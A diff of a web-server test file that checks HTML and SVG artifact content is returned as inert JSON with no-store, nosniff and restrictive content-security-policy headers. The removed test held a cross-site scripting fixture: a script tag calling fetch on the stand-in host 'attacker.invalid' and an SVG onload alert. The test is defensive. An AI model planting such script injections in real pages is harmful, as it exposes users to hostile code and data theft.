@@ -217,32 +217,50 @@ describe('authenticated workbench HTTP boundary', () => {
     ).toBe(413);
     expect(ports.save).not.toHaveBeenCalled();
   });
-  it('returns HTML and SVG bytes inside inert JSON with restrictive headers', async () => {
-    const html =
-      '<script>fetch("https://attacker.invalid")</script><svg onload="alert(1)" />';
-    ports.read.mockResolvedValue(Buffer.from(html));
-    for (const mediaType of ['text/html', 'image/svg+xml']) {
+  it.each([
+    ['text/html', '<p>Report</p>'],
+    [
+      'image/svg+xml',
+      '<svg xmlns="http://www.w3.org/2000/svg"><title>Report</title></svg>',
+    ],
+  ])(
+    'returns %s inside inert JSON with restrictive headers',
+    async (mediaType, text) => {
+      const bytes = Buffer.from(text);
+      ports.read.mockResolvedValue(bytes);
+      ports.storage.get.mockImplementation(async () =>
+        new Blob([text]).stream(),
+      );
       ports.get.mockResolvedValue({
         id,
         kind: 'document',
-        object: { mediaType, sizeBytes: html.length },
+        object: {
+          mediaType,
+          sizeBytes: bytes.length,
+          checksum:
+            'sha256:' + createHash('sha256').update(bytes).digest('hex'),
+        },
       });
       const response = await artifactHttp(request(), 'content', sessionId, id);
+      expect(response.status).toBe(200);
       expect(response.headers.get('content-type')).toContain(
         'application/json',
       );
-      expect(response.headers.get('cache-control')).toContain('no-store');
-      expect(response.headers.get('x-content-type-options')).toBe('nosniff');
-      expect(response.headers.get('content-security-policy')).toContain(
-        "default-src 'none'",
+      expectPrivateHeaders(response);
+      expect(await response.json()).toEqual(
+        mediaType === 'text/html'
+          ? { kind: 'html', base64: bytes.toString('base64') }
+          : {
+              kind: 'text',
+              mediaType: 'text/plain',
+              text,
+              offset: 1,
+              lines: 1,
+              eof: true,
+            },
       );
-      expect(await response.json()).toEqual({
-        kind: mediaType === 'text/html' ? 'html' : 'image',
-        base64: Buffer.from(html).toString('base64'),
-        ...(mediaType === 'image/svg+xml' ? { mediaType } : {}),
-      });
-    }
-  });
+    },
+  );
   it('does not inline large or unsupported binaries', async () => {
     for (const object of [
       { mediaType: 'application/pdf', sizeBytes: 32 * 1024 * 1024 + 1 },
